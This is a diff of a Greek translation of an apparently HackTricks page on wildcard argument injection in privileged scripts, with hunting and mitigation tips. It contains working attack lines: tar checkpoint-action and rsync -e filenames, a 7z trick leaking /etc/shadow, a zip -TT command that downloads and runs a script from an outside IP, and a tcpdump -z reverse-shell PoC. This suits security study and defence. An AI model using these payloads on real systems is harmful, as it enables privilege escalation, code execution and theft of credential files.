@@ -1,14 +1,14 @@
-# Επιπλέον τεχνάσματα με wildcards
+# <span class="translation-source-anchor" id="wildcards-spare-tricks"></span>Κόλπα παράκαμψης με μπαλαντέρ
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> Η **εισαγωγή ορισμάτων** μέσω wildcard (γνωστή και ως *glob*) συμβαίνει όταν ένα προνομιούχο script εκτελεί ένα δυαδικό αρχείο Unix όπως τα `tar`, `chown`, `rsync`, `zip`, `7z`, … με ένα wildcard χωρίς εισαγωγικά, όπως το `*`.  
-> Επειδή το shell επεκτείνει το wildcard **πριν** εκτελέσει το δυαδικό αρχείο, ένας επιτιθέμενος που μπορεί να δημιουργήσει αρχεία στον κατάλογο εργασίας μπορεί να φτιάξει ονόματα αρχείων που αρχίζουν με `-`, ώστε να ερμηνεύονται ως **επιλογές αντί για δεδομένα**, εισάγοντας ουσιαστικά αυθαίρετες σημαίες ή ακόμη και εντολές.<sup>[[6]](#references)</sup>
-> Σε αυτήν τη σελίδα συγκεντρώνονται οι πιο χρήσιμες τεχνικές, πρόσφατες έρευνες και σύγχρονες μέθοδοι ανίχνευσης για την περίοδο 2023-2025.
+> Η **εισαγωγή ορισμάτων** μέσω μπαλαντέρ (γνωστή και ως *glob*) συμβαίνει όταν ένα προνομιούχο σενάριο εκτελεί ένα δυαδικό αρχείο Unix, όπως τα `tar`, `chown`, `rsync`, `zip`, `7z`, … με ένα μη προστατευμένο μπαλαντέρ, όπως το `*`.  
+> Επειδή το κέλυφος επεκτείνει το μπαλαντέρ **πριν** από την εκτέλεση του δυαδικού αρχείου, ένας εισβολέας που μπορεί να δημιουργεί αρχεία στον κατάλογο εργασίας μπορεί να φτιάξει ονόματα αρχείων που αρχίζουν με `-`, ώστε να ερμηνεύονται ως **επιλογές αντί για δεδομένα**, παρεισάγοντας έτσι αυθαίρετες σημαίες ή ακόμη και εντολές.<sup>[[6]](#references)</sup>
+> Αυτή η σελίδα συγκεντρώνει τις πιο χρήσιμες τεχνικές, πρόσφατες έρευνες και σύγχρονες μεθόδους ανίχνευσης για την περίοδο 2023–2025.
 
 ## chown / chmod
 
-Μπορείτε να **αντιγράψετε τον ιδιοκτήτη/την ομάδα ή τα δικαιώματα από ένα αρχείο αναφοράς**, καταχρώμενοι τη σημαία `--reference` όταν ένα όνομα αρχείου που μοιάζει με επιλογή επεκτείνεται από wildcard.<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
+Μπορείτε να **αντιγράψετε τον κάτοχο/την ομάδα ή τα δικαιώματα από ένα αρχείο αναφοράς** εκμεταλλευόμενοι τη σημαία `--reference`, όταν ένα όνομα αρχείου που μοιάζει με επιλογή επεκτείνεται από μπαλαντέρ.<sup>[[6]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -17,25 +17,25 @@ chmod 777 -- .drf.php
 touch -- "--reference=.drf.php"   # ← filename becomes an argument
 ```
 
-Όταν ο root εκτελέσει αργότερα κάτι όπως:
+Όταν αργότερα ο root εκτελέσει κάτι όπως:
 
 ```bash
 chown -R alice:alice *.php
 chmod -R 644 *.php
 ```
 
-Το expanded `--reference=.drf.php` υπερισχύει του ρητού owner/mode, με αποτέλεσμα τα αρχεία που ταιριάζουν να κληρονομούν τα metadata από το `.drf.php` (και, με την παραπάνω ρύθμιση, να είναι εγγράψιμα από τον attacker).<sup>[[6]](#references)</sup>
+Το επεκταμένο `--reference=.drf.php` υπερισχύει του ρητά καθορισμένου κατόχου/τρόπου πρόσβασης, με αποτέλεσμα τα αντίστοιχα αρχεία να κληρονομούν τα μεταδεδομένα από το `.drf.php` (και, με την παραπάνω ρύθμιση, να γίνονται εγγράψιμα από τον εισβολέα).<sup>[[6]](#references)</sup>
 
-Ελέγξτε ολόκληρο το privileged helper, όχι μόνο τη γραμμή `chown`. Μια αλλαγή ownership μπορεί να αφαιρέσει τα set-user-ID ή set-group-ID bits· [το POSIX αφήνει την privileged περίπτωση να καθορίζεται από την υλοποίηση](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html). Ένα μεταγενέστερο `chmod` στην ίδια εργασία μπορεί να επαναφέρει αυτά τα bits σε αρχεία που είχε επιλέξει νωρίτερα, αλλάζοντας το αποτέλεσμα. Επιβεβαιώστε την πραγματική σειρά των εντολών, τον εγγράψιμο κατάλογο του glob, τη συμπεριφορά για το επηρεαζόμενο αρχείο και τους συνδέσμους, τον owner και το mode που προκύπτουν, καθώς και αν το mount τηρεί τα set-user-ID bits, προτού θεωρήσετε ότι πρόκειται για διαδρομή εκτέλεσης με αναβαθμισμένα δικαιώματα. Αν το helper δεν είναι αναγνώσιμο, αυτά τα βήματα παραμένουν άγνωστα.
+Εξετάστε ολόκληρο το προνομιούχο βοηθητικό πρόγραμμα, όχι μόνο τη γραμμή `chown`. Η αλλαγή ιδιοκτησίας μπορεί να αφαιρέσει τα bit set-user-ID ή set-group-ID· το [POSIX αφήνει την περίπτωση με προνόμια απροσδιόριστη από την υλοποίηση](https://pubs.opengroup.org/onlinepubs/9699919799.2013edition/functions/chown.html). Ένα μεταγενέστερο `chmod` στην ίδια εργασία μπορεί να επαναφέρει αυτά τα bit στα αρχεία που είχε επιλέξει νωρίτερα, αλλάζοντας το αποτέλεσμα. Επιβεβαιώστε την πραγματική σειρά εντολών, τον εγγράψιμο κατάλογο του glob, το αρχείο που επηρεάζεται και τη συμπεριφορά των συνδέσμων, τον τελικό κάτοχο και τρόπο πρόσβασης, καθώς και αν το σύστημα αρχείων τηρεί τα bit set-user-ID, προτού το θεωρήσετε διαδρομή εκμετάλλευσης προνομίων. Αν το βοηθητικό πρόγραμμα δεν είναι αναγνώσιμο, αυτά τα βήματα παραμένουν άγνωστα.
 
-*PoC & tool*: [`wildpwn`](https://github.com/localh0t/wildpwn) (combined attack).<sup>[[7]](#references)</sup>
+*PoC και εργαλείο*: [`wildpwn`](https://github.com/localh0t/wildpwn) (συνδυασμένη επίθεση).<sup>[[7]](#references)</sup>
 Δείτε επίσης την κλασική εργασία της DefenseCode για λεπτομέρειες.<sup>[[6]](#references)</sup>
 
 ---
 
-## GNU `cp` σε privileged script
+## <span class="translation-source-anchor" id="gnu-cp-in-a-privileged-script"></span>GNU `cp` σε προνομιούχο σενάριο
 
-Ελέγξτε ένα script που εκτελείται ως root και αντιγράφει από τον κατάλογο εργασίας που έχει επιλέξει ο caller, χρησιμοποιώντας ένα απλό glob, όπως `cp .version * /etc/app/staged/`, όταν ένας χρήστης με χαμηλότερα δικαιώματα μπορεί να δημιουργεί filenames εκεί. Το GNU `cp` μπορεί να ερμηνεύσει ως option ένα filename που αρχίζει με παύλα και έχει προκύψει από το `*`. Η επιλογή `--preserve=mode` μπορεί να διατηρήσει τα source mode bits σε ένα νέο αντίγραφο, ενώ η `--target-directory` μπορεί να αλλάξει τον προορισμό της αντιγραφής. Για να επαληθευτεί οποιοδήποτε από αυτά τα αποτελέσματα, πρέπει να ελεγχθούν το ακριβές branch του script, η κατάσταση του προορισμού, τα effective privileges, η πολιτική του filesystem και η συμπεριφορά του GNU `cp`· το κείμενο ενός sudo rule ή script από μόνο του δεν αποδεικνύει privilege escalation. Η προσθήκη `./` πριν από τα operands ή ο τερματισμός της ανάλυσης των options με `--` αποτρέπει αυτήν την ερμηνεία filename που αρχίζει με παύλα από το GNU `cp` ([GNU Coreutils FAQ](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [`cp` manual](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html)).
+Εξετάστε ένα σενάριο που εκτελείται ως root και αντιγράφει από τον κατάλογο εργασίας που έχει επιλέξει ο καλών, χρησιμοποιώντας ένα απλό glob, όπως το `cp .version * /etc/app/staged/`, όταν ένας χρήστης με λιγότερα προνόμια μπορεί να δημιουργεί εκεί ονόματα αρχείων. Το GNU `cp` μπορεί να ερμηνεύσει ως επιλογή ένα όνομα αρχείου που αρχίζει με παύλα και προκύπτει από την επέκταση του `*`. Η επιλογή `--preserve=mode` μπορεί να διατηρήσει τα bit δικαιωμάτων της πηγής στο νέο αντίγραφο, ενώ η `--target-directory` μπορεί να αλλάξει τον προορισμό της αντιγραφής. Για να επιβεβαιωθεί οποιοδήποτε από αυτά τα αποτελέσματα, πρέπει να επαληθευτούν ο ακριβής κλάδος του σεναρίου, η κατάσταση του προορισμού, τα ενεργά προνόμια, η πολιτική του συστήματος αρχείων και η συμπεριφορά του GNU `cp`· το κείμενο ενός κανόνα sudo ή ενός σεναρίου από μόνο του δεν αποδεικνύει κλιμάκωση προνομίων. Η προσθήκη προθέματος `./` στα τελεστέα ή ο τερματισμός της ανάλυσης επιλογών με `--` αποτρέπει αυτή την ερμηνεία ονομάτων που αρχίζουν με παύλα στο GNU `cp` ([Συχνές ερωτήσεις του GNU Coreutils](https://www.gnu.org/software/coreutils/faq/coreutils-faq.html), [εγχειρίδιο του `cp`](https://www.gnu.org/software/coreutils/manual/html_node/cp-invocation.html)).
 
 ---
 
@@ -43,7 +43,7 @@ chmod -R 644 *.php
 
 ### GNU tar
 
-Εκτελέστε αυθαίρετες εντολές καταχρώμενοι τη δυνατότητα **checkpoint** του GNU tar και τις checkpoint actions.<sup>[[10]](#references)</sup>
+Εκτελέστε αυθαίρετες εντολές εκμεταλλευόμενοι τη λειτουργία **checkpoint** του GNU tar και τις ενέργειες checkpoint.<sup>[[10]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
@@ -53,30 +53,30 @@ touch -- "--checkpoint=1"
 touch -- "--checkpoint-action=exec=sh shell.sh"
 ```
 
-Μόλις το root εκτελέσει π.χ. `tar -czf /root/backup.tgz *`, το `shell.sh` εκτελείται ως root.<sup>[[10]](#references)</sup>
+Μόλις ο root εκτελέσει, για παράδειγμα, το `tar -czf /root/backup.tgz *`, εκτελείται ως root το `shell.sh`.<sup>[[10]](#references)</sup>
 
-### bsdtar / macOS: προειδοποίηση για την παράκαμψη του compressor
+### <span class="translation-source-anchor" id="bsdtar--macos-compressor-override-caveat"></span>Παράκαμψη συμπιεστή με bsdtar / macOS: επιφύλαξη
 
-Το προεπιλεγμένο `tar` στις πρόσφατες εκδόσεις του macOS (που βασίζεται στο `libarchive`) δεν παρέχει τη διεπαφή `--checkpoint` του GNU tar, αλλά το bsdtar τεκμηριώνει την επιλογή **--use-compress-program** για την επιλογή εξωτερικού compressor.<sup>[[11]](#references)</sup>
+Το προεπιλεγμένο `tar` στις πρόσφατες εκδόσεις του macOS (που βασίζεται στο `libarchive`) *δεν* παρέχει τη διεπαφή `--checkpoint` του GNU tar, αλλά το bsdtar τεκμηριώνει την επιλογή **--use-compress-program** για την επιλογή εξωτερικού συμπιεστή.<sup>[[11]](#references)</sup>
 
 ```bash
 # macOS example
 touch -- "--use-compress-program=sh"
 ```
-Όταν ένα privileged script εκτελεί `tar -cf backup.tar *`, επιλέγεται το `sh` μέσω του `PATH` του θύματος και το bsdtar το εκκινεί ως compressor.<sup>[[11]](#references)</sup> Αυτό αποδεικνύει option injection, αλλά από μόνο του δεν αποτελεί αξιόπιστο arbitrary-command primitive: ένα filename που δημιουργείται από wildcard δεν μπορεί να περιέχει `/`, ενώ το bsdtar παρέχει δεδομένα αρχειοθέτησης και όχι μια εντολή shell που έχει επιλέξει ο attacker. Για την εκτέλεση κώδικα απαιτείται επιπλέον ένα ελεγχόμενο εκτελέσιμο που εντοπίζεται μέσω του `PATH` ή ένα άλλο κανάλι ορισμάτων μέσω του οποίου μπορεί να δοθεί ένα χρήσιμο πρόγραμμα.
+Όταν ένα προνομιούχο σκριπτ εκτελεί `tar -cf backup.tar *`, αυτό επιλέγει το `sh` μέσω της `PATH` του θύματος και το bsdtar το εκκινεί ως συμπιεστή.<sup>[[11]](#references)</sup> Αυτό αποδεικνύει την έγχυση επιλογών, αλλά από μόνο του δεν αποτελεί αξιόπιστο μηχανισμό αυθαίρετης εκτέλεσης εντολών: ένα όνομα αρχείου που δημιουργείται από χαρακτήρα μπαλαντέρ δεν μπορεί να περιέχει `/`, και το bsdtar παρέχει δεδομένα αρχειοθήκης αντί για εντολή κελύφους που έχει επιλέξει ο επιτιθέμενος. Η εκτέλεση κώδικα απαιτεί επιπλέον ένα ελεγχόμενο εκτελέσιμο που επιλύεται μέσω της `PATH` ή ένα άλλο κανάλι ορισμάτων μέσω του οποίου μπορεί να προσδιοριστεί ένα χρήσιμο πρόγραμμα.
 
 ---
 
 ## rsync
 
-Το `rsync` σάς επιτρέπει να παρακάμψετε το remote shell ή το remote binary μέσω flags γραμμής εντολών, όπως τα `-e` και `--rsync-path`.<sup>[[12]](#references)</sup>
+Το `rsync` επιτρέπει την παράκαμψη του απομακρυσμένου κελύφους ή του απομακρυσμένου δυαδικού αρχείου μέσω σημαιών γραμμής εντολών, όπως οι `-e` και `--rsync-path`.<sup>[[12]](#references)</sup>
 
 ```bash
 # attacker-controlled directory
 touch -- "-e sh shell.sh"        # -e <cmd> => use <cmd> instead of ssh
 ```
 
-Αν αργότερα το root αρχειοθετήσει τον κατάλογο με `rsync -az * backup:/srv/`, το injected flag μπορεί να εκτελέσει ένα shell μέσω του μηχανισμού remote-shell.<sup>[[7]](#references)[[12]](#references)</sup>
+Αν αργότερα ο root αρχειοθετήσει τον κατάλογο με `rsync -az * backup:/srv/`, η εγχυμένη σημαία μπορεί να εκτελέσει ένα κέλυφος μέσω του μηχανισμού απομακρυσμένου κελύφους.<sup>[[7]](#references)[[12]](#references)</sup>
 
 *PoC*: [`wildpwn`](https://github.com/localh0t/wildpwn) (λειτουργία `rsync`).
 
@@ -84,7 +84,7 @@ touch -- "-e sh shell.sh"        # -e <cmd> => use <cmd> instead of ssh
 
 ## 7-Zip / 7z / 7za
 
-Ακόμα κι όταν το privileged script προσθέτει *αμυντικά* το `--` πριν από το wildcard (για να σταματήσει την ανάλυση των options), το CLI του 7-Zip δέχεται **αρχεία λίστας αρχείων** αν το όνομα του αρχείου έχει μπροστά το `@`. Συνδυάζοντάς το με ένα symlink, μπορείτε να κάνετε *exfiltrate αυθαίρετα αρχεία*.<sup>[[13]](#references)</sup>
+Ακόμη κι όταν το προνομιούχο σκριπτ προσθέτει *αμυντικά* το πρόθεμα `--` στον χαρακτήρα μπαλαντέρ (για να σταματήσει την ανάλυση επιλογών), το CLI του 7-Zip δέχεται **αρχεία λίστας** αν το όνομα αρχείου έχει ως πρόθεμα το `@`. Αν το συνδυάσετε με συμβολικό σύνδεσμο, μπορείτε να *εξαγάγετε αυθαίρετα αρχεία*.<sup>[[13]](#references)</sup>
 
 ```bash
 # directory writable by low-priv user
@@ -99,17 +99,17 @@ touch @root.txt                  # tells 7z to use root.txt as file list
 7za a /backup/`date +%F`.7z -t7z -snl -- *
 ```
 
-Το 7-Zip θα προσπαθήσει να διαβάσει το `root.txt` (→ `/etc/shadow`) ως λίστα αρχείων και θα τερματίσει, **εκτυπώνοντας τα περιεχόμενα στο stderr**.<sup>[[13]](#references)</sup>
+Το 7-Zip θα επιχειρήσει να διαβάσει το `root.txt` (→ `/etc/shadow`) ως αρχείο λίστας και θα διακόψει την εκτέλεση, **εμφανίζοντας τα περιεχόμενα στο stderr**.<sup>[[13]](#references)</sup>
 
-Αυτό λειτουργεί ακόμα και με `-- *`, επειδή το CLI του 7-Zip δέχεται ρητά τόσο κανονικά ονόματα αρχείων όσο και `@listfiles` ως ορίσματα θέσης. Έτσι, ένα κυριολεκτικό όνομα αρχείου όπως το `@root.txt` εξακολουθεί να αντιμετωπίζεται με ειδικό τρόπο.<sup>[[13]](#references)</sup>
+Αυτό παρακάμπτει το `-- *`, επειδή το CLI του 7-Zip δέχεται ρητά τόσο κανονικά ονόματα αρχείων όσο και `@listfiles` ως ορίσματα θέσης, οπότε ένα κυριολεκτικό όνομα αρχείου όπως το `@root.txt` εξακολουθεί να αντιμετωπίζεται ειδικά.<sup>[[13]](#references)</sup>
 
 ---
 
 ## zip
 
-Υπάρχουν δύο πολύ πρακτικές primitive τεχνικές όταν μια εφαρμογή περνά ελεγχόμενα από τον χρήστη ονόματα αρχείων στο `zip` (είτε μέσω wildcard είτε απαριθμώντας ονόματα χωρίς `--`).<sup>[[2]](#references)[[3]](#references)</sup>
+Υπάρχουν δύο πολύ πρακτικοί μηχανισμοί όταν μια εφαρμογή περνά στο `zip` ονόματα αρχείων που ελέγχονται από τον χρήστη (είτε μέσω χαρακτήρα μπαλαντέρ είτε απαριθμώντας ονόματα χωρίς `--`).<sup>[[2]](#references)[[3]](#references)</sup>
 
-- RCE μέσω test hook: Το `-T` ενεργοποιεί το «test archive» και το `-TT <cmd>` αντικαθιστά το πρόγραμμα ελέγχου με ένα αυθαίρετο πρόγραμμα (πλήρης μορφή: `--unzip-command <cmd>`). Αν μπορείτε να εισαγάγετε ονόματα αρχείων που αρχίζουν με `-`, χωρίστε τα flags σε διακριτά ονόματα αρχείων, ώστε να λειτουργήσει η ανάλυση των short options.<sup>[[2]](#references)[[3]](#references)</sup>
+- RCE μέσω δοκιμαστικού hook: Το `-T` ενεργοποιεί τη «δοκιμή αρχειοθήκης» και το `-TT <cmd>` αντικαθιστά το πρόγραμμα δοκιμής με ένα αυθαίρετο πρόγραμμα (η πλήρης μορφή είναι: `--unzip-command <cmd>`). Αν μπορείτε να εισαγάγετε ονόματα αρχείων που αρχίζουν με `-`, κατανείμετε τις σημαίες σε διαφορετικά ονόματα αρχείων, ώστε να λειτουργήσει η ανάλυση σύντομων επιλογών.<sup>[[2]](#references)[[3]](#references)</sup>
 
 ```bash
 # Attacker-controlled filenames (e.g., in an upload directory)
@@ -121,9 +121,9 @@ touch @root.txt                  # tells 7z to use root.txt as file list
 ```
 
 Σημειώσεις
-- ΜΗΝ δοκιμάσετε ένα μόνο όνομα αρχείου όπως `'-T -TT <cmd>'` — οι σύντομες επιλογές αναλύονται ανά χαρακτήρα και αυτό θα αποτύχει. Χρησιμοποιήστε ξεχωριστά tokens, όπως φαίνεται.<sup>[[3]](#references)</sup>
-- Αν η εφαρμογή αφαιρεί τις κάθετες από τα ονόματα αρχείων, κάντε λήψη από έναν σκέτο host/IP (προεπιλεγμένη διαδρομή `/index.html`) και αποθηκεύστε τοπικά με `-O`, έπειτα εκτελέστε το.<sup>[[3]](#references)</sup>
-- Μπορείτε να αποσφαλματώσετε την ανάλυση με το `-sc` (εμφάνιση των argv μετά την επεξεργασία) ή το `-h2` (περισσότερη βοήθεια), για να κατανοήσετε πώς χρησιμοποιούνται τα tokens σας.<sup>[[3]](#references)</sup>
+- ΜΗΝ επιχειρήσετε να χρησιμοποιήσετε ένα μόνο όνομα αρχείου όπως το `'-T -TT <cmd>'` — οι σύντομες επιλογές αναλύονται χαρακτήρα προς χαρακτήρα και αυτό θα αποτύχει. Χρησιμοποιήστε ξεχωριστά διακριτά στοιχεία, όπως φαίνεται.<sup>[[3]](#references)</sup>
+- Αν η εφαρμογή αφαιρεί τις κάθετες από τα ονόματα αρχείων, κάντε λήψη από ένα γυμνό όνομα κεντρικού υπολογιστή/IP (προεπιλεγμένη διαδρομή `/index.html`) και αποθηκεύστε τοπικά με `-O`, έπειτα εκτελέστε το.<sup>[[3]](#references)</sup>
+- Μπορείτε να εντοπίσετε σφάλματα στην ανάλυση με το `-sc` (εμφάνιση των argv μετά την επεξεργασία) ή το `-h2` (περισσότερη βοήθεια), για να κατανοήσετε πώς καταναλώνονται τα στοιχεία σας.<sup>[[3]](#references)</sup>
 
 Παράδειγμα (τοπική συμπεριφορά στο zip 3.0).<sup>[[3]](#references)</sup>
 
@@ -132,33 +132,33 @@ zip test.zip -T '-TT wget 10.10.14.17/shell.sh' test.pcap    # fails to parse
 zip test.zip -T '-TT wget 10.10.14.17 -O s.sh; bash s.sh' test.pcap  # runs wget + bash
 ```
 
-- Data exfil/leak: Αν το web layer εμφανίζει το `stdout/stderr` του `zip` (συνηθισμένο με αφελείς wrappers), injected flags όπως το `--help` ή σφάλματα από μη έγκυρες επιλογές θα εμφανιστούν στην HTTP απόκριση, επιβεβαιώνοντας command-line injection και βοηθώντας στη ρύθμιση του payload.<sup>[[3]](#references)</sup>
+- Εξαγωγή/διαρροή δεδομένων: Αν το επίπεδο ιστού εμφανίζει το stdout/stderr του `zip` (συνηθισμένο σε απλοϊκούς wrappers), εγχυμένες σημαίες όπως η `--help` ή σφάλματα από εσφαλμένες επιλογές θα εμφανιστούν στην απόκριση HTTP, επιβεβαιώνοντας την έγχυση στη γραμμή εντολών και διευκολύνοντας τη ρύθμιση του payload.<sup>[[3]](#references)</sup>
 
 ---
 
-## Πρόσθετα υποψήφια σημεία για option injection
+## <span class="translation-source-anchor" id="additional-option-injection-candidates"></span>Πρόσθετοι υποψήφιοι για έγχυση επιλογών
 
-Όταν ένας προνομιούχος wrapper επεκτείνει έναν εγγράψιμο κατάλογο με wildcard, αξίζει να ελεγχθούν τα τεκμηριωμένα hooks επιλογών.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+Όταν ένα προνομιούχο wrapper επεκτείνει έναν εγγράψιμο κατάλογο με χαρακτήρα μπαλαντέρ, αξίζει να ελέγξετε αυτά τα τεκμηριωμένα σημεία εισαγωγής επιλογών.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
-| Binary | Flag προς κατάχρηση | Επίδραση |
+| Δυαδικό αρχείο | Σημαία προς εκμετάλλευση | Επίδραση |
 | --- | --- | --- |
-| `flock` | `-c <cmd>` | Περνά μια συμβολοσειρά εντολής σε ένα shell |
-| `git`   | `-c core.sshCommand=<cmd>` | Χρησιμοποιεί το `<cmd>` αντί για SSH για Git fetch/push |
-| `scp`   | `-S <program>` | Χρησιμοποιεί εναλλακτικό πρόγραμμα σύνδεσης συμβατό με SSH |
+| `flock` | `-c <cmd>` | Μεταβίβαση μιας συμβολοσειράς εντολής σε ένα κέλυφος |
+| `git`   | `-c core.sshCommand=<cmd>` | Χρήση του `<cmd>` αντί του SSH για λήψη/αποστολή μέσω Git |
+| `scp`   | `-S <program>` | Χρήση εναλλακτικού προγράμματος σύνδεσης συμβατού με SSH |
 
-Αυτά τα primitives είναι χρήσιμα για ελέγχους πέρα από τις κλασικές περιπτώσεις *tar/rsync/zip*.
+Αυτά τα πρωτογενή εργαλεία είναι χρήσιμα για ελέγχους πέρα από τα κλασικά *tar/rsync/zip* .
 
 ---
 
-## Εντοπισμός ευάλωτων wrappers και jobs
+## <span class="translation-source-anchor" id="hunting-vulnerable-wrappers-and-jobs"></span>Εντοπισμός ευάλωτων wrappers και εργασιών
 
-Πρόσφατες μελέτες περιπτώσεων και οδηγίες ανίχνευσης δείχνουν ότι το wildcard/argv injection δεν είναι πλέον μόνο πρόβλημα **cron + tar**.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> Η ίδια κατηγορία σφάλματος εξακολουθεί να εμφανίζεται σε:
+Πρόσφατες μελέτες περιστατικών και οδηγίες εντοπισμού δείχνουν ότι η έγχυση μέσω wildcard/argv δεν είναι πλέον απλώς πρόβλημα **cron + tar** .<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup> Η ίδια κατηγορία σφαλμάτων εξακολουθεί να εμφανίζεται σε:
 
-- λειτουργίες web που «κατεβάζουν τα πάντα ως zip/tar» από καταλόγους μεταφορτώσεων που ελέγχονται από τον επιτιθέμενο
-- κελύφη αποσφαλμάτωσης προμηθευτών/συσκευών που εκθέτουν έναν wrapper του **tcpdump** με πεδία ονόματος αρχείου/φίλτρου που ελέγχονται από τον επιτιθέμενο
-- εργασίες backup ή rotation που καλούν `tar`, `rsync`, `7z`, `zip`, `chown` ή `chmod` σε εγγράψιμους καταλόγους
+- λειτουργίες ιστού που «κατεβάζουν τα πάντα ως zip/tar» από καταλόγους μεταφορτώσεων που ελέγχονται από εισβολείς
+- κελύφη εντοπισμού σφαλμάτων προμηθευτών/συσκευών που εκθέτουν ένα wrapper του **tcpdump** με πεδία ονόματος αρχείου/φίλτρου που ελέγχονται από εισβολείς
+- εργασίες δημιουργίας αντιγράφων ασφαλείας ή εναλλαγής που καλούν τα `tar`, `rsync`, `7z`, `zip`, `chown` ή `chmod` σε εγγράψιμους καταλόγους
 
-Χρήσιμες εντολές για αρχική διαλογή (η κλήση του `pspy` χρησιμοποιεί τα τεκμηριωμένα flags για συμβάντα διεργασιών/αρχείων και για το χρονικό διάστημα).<sup>[[14]](#references)</sup>
+Χρήσιμες εντολές αρχικής διαλογής (η κλήση του `pspy` χρησιμοποιεί τις τεκμηριωμένες σημαίες του για συμβάντα διεργασιών/αρχείων και για το διάστημα).<sup>[[14]](#references)</sup>
 
 ```bash
 # Hunt for interesting binaries fed with globs or positional user data
@@ -174,24 +174,24 @@ sudo -l
 rg -n 'tcpdump|zip|tar|rsync' /etc/sudoers /etc/sudoers.d 2>/dev/null
 ```
 
-Ευρεστικοί κανόνες:
+Γρήγοροι εμπειρικοί κανόνες:
 
-- Το `-- *` είναι καλή λύση για πολλά εργαλεία GNU, αλλά **όχι** για τα `7z`/`7za`, επειδή τα `@listfiles` αναλύονται ξεχωριστά.<sup>[[13]](#references)</sup>
-- Για το `zip`, αναζητήστε wrappers που απαριθμούν απευθείας ονόματα αρχείων τα οποία ελέγχει ο χρήστης· το short-option splitting (`-T` + `-TT <cmd>`) εξακολουθεί να λειτουργεί ακόμη κι αν δεν υπάρχει shell glob.<sup>[[2]](#references)[[3]](#references)</sup>
-- Για το `tcpdump`, δώστε ιδιαίτερη προσοχή σε wrappers που σας επιτρέπουν να ελέγχετε **ονόματα αρχείων εξόδου**, **ρυθμίσεις εναλλαγής αρχείων** ή ορίσματα **αναπαραγωγής αρχείου καταγραφής πακέτων**.<sup>[[18]](#references)</sup>
+- Το `-- *` αποτελεί καλή λύση για πολλά εργαλεία GNU, αλλά **όχι** για τα `7z`/`7za`, επειδή τα `@listfiles` αναλύονται ξεχωριστά.<sup>[[13]](#references)</sup>
+- Για το `zip`, αναζητήστε wrappers που απαριθμούν απευθείας ονόματα αρχείων ελεγχόμενα από τον χρήστη· η διάσπαση σύντομων επιλογών (`-T` + `-TT <cmd>`) εξακολουθεί να λειτουργεί ακόμη και χωρίς glob του κελύφους.<sup>[[2]](#references)[[3]](#references)</sup>
+- Για το `tcpdump`, δώστε ιδιαίτερη προσοχή σε wrappers που σας επιτρέπουν να ελέγχετε **ονόματα αρχείων εξόδου**, **ρυθμίσεις εναλλαγής** ή ορίσματα **αναπαραγωγής αρχείου καταγραφής** .<sup>[[18]](#references)</sup>
 
 ---
 
-## tcpdump rotation hooks (-G/-W/-z): RCE μέσω argv injection σε wrappers
+## <span class="translation-source-anchor" id="tcpdump-rotation-hooks--g-w-z-rce-via-argv-injection-in-wrappers"></span>Σημεία εισαγωγής εναλλαγής του tcpdump (-G/-W/-z): RCE μέσω έγχυσης argv σε wrappers
 
-Όταν ένα restricted shell ή ένας vendor wrapper δημιουργεί τη γραμμή εντολών του `tcpdump` συνενώνοντας πεδία που ελέγχει ο χρήστης (π.χ. μια παράμετρο «όνομα αρχείου»), χωρίς αυστηρό quoting/validation, μπορείτε να παρεισφρήσετε πρόσθετα flags του `tcpdump`. Ο συνδυασμός των `-G` (εναλλαγή αρχείων βάσει χρόνου), `-W` (περιορισμός του αριθμού των αρχείων) και `-z <cmd>` (εντολή μετά την εναλλαγή αρχείου) επιτρέπει την αυθαίρετη εκτέλεση εντολών ως ο χρήστης που εκτελεί το tcpdump (συχνά ως root σε συσκευές).<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
+Όταν ένα περιορισμένο κέλυφος ή wrapper προμηθευτή δημιουργεί μια γραμμή εντολών `tcpdump` συνενώνοντας πεδία που ελέγχονται από τον χρήστη (π.χ. μια παράμετρο «όνομα αρχείου») χωρίς αυστηρή παράθεση/επικύρωση, μπορείτε να εισαγάγετε κρυφά πρόσθετες σημαίες `tcpdump`. Ο συνδυασμός των `-G` (εναλλαγή βάσει χρόνου), `-W` (περιορισμός του αριθμού αρχείων) και `-z <cmd>` (εντολή μετά την εναλλαγή) επιτρέπει την εκτέλεση αυθαίρετων εντολών ως ο χρήστης που εκτελεί το tcpdump (συχνά ως root σε συσκευές).<sup>[[1]](#references)[[4]](#references)[[18]](#references)</sup>
 
-Προϋποθέσεις:
+Preconditions:
 
-- Μπορείτε να επηρεάσετε το `argv` που περνά στο `tcpdump` (π.χ. μέσω ενός wrapper όπως το `/debug/tcpdump --filter=... --file-name=<HERE>`).<sup>[[4]](#references)[[18]](#references)</sup>
-- Ο wrapper δεν καθαρίζει τα κενά ή τα tokens του πεδίου ονόματος αρχείου που αρχίζουν με `-`.<sup>[[4]](#references)</sup>
+- Μπορείτε να επηρεάσετε το `argv` που μεταβιβάζεται στο `tcpdump` (π.χ. μέσω ενός wrapper όπως το `/debug/tcpdump --filter=... --file-name=<HERE>`).<sup>[[4]](#references)[[18]](#references)</sup>
+- Το wrapper δεν καθαρίζει τα κενά ή τα διακριτικά που αρχίζουν με `-` στο πεδίο ονόματος αρχείου.<sup>[[4]](#references)</sup>
 
-Κλασικό PoC (εκτελεί ένα script reverse shell από διαδρομή με δικαίωμα εγγραφής).<sup>[[4]](#references)[[18]](#references)</sup>
+Κλασικό PoC (εκτελεί ένα σενάριο αντίστροφου κελύφους από εγγράψιμη διαδρομή).<sup>[[4]](#references)[[18]](#references)</sup>
 
 ```sh
 # Reverse shell payload saved on the device (e.g., USB, tmpfs)
@@ -211,32 +211,32 @@ nc -6 -lvnp 4444 &
 printf x | nc -u -6 [victim_ipv6] 1234
 ```
 
-Λεπτομέρειες:
+Details:
 
